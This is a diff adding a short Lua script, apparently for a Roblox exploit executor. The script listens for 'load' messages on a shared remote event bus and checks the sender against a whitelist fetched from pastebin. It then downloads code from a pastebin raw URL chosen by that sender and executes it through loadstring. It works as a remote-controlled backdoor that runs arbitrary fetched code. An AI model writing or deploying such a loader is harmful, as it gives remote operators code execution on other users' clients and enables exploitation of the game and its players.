@@ -1,1 +1,27 @@
+local Players = game:GetService("Players")
+local bus = (getgenv and getgenv().Remote) or _G.Remote
+if not bus then return end
 
+local function inServer(name)
+	name = name:lower()
+	for _, p in ipairs(Players:GetPlayers()) do
+		if p.Name:lower() == name then return true end
+	end
+end
+
+local function inList(name)
+	local raw = game:HttpGet("https://pastebin.com/raw/bad141Vc")
+	name = name:lower()
+	for line in raw:gmatch("[^\r\n]+") do
+		if line:match("^%s*(.-)%s*$"):lower() == name then return true end
+	end
+end
+
+bus.Event:Connect(function(p)
+	if type(p) ~= "table" or p.event ~= "load" then return end
+	local u, id = p.username, p.args and p.args[1]
+	if not u or not id or not inServer(u) or not inList(u) then return end
+	local code = game:HttpGet("https://pastebin.com/raw/" .. tostring(id))
+	local fn = loadstring(code)
+	if fn then pcall(fn) end
+end)
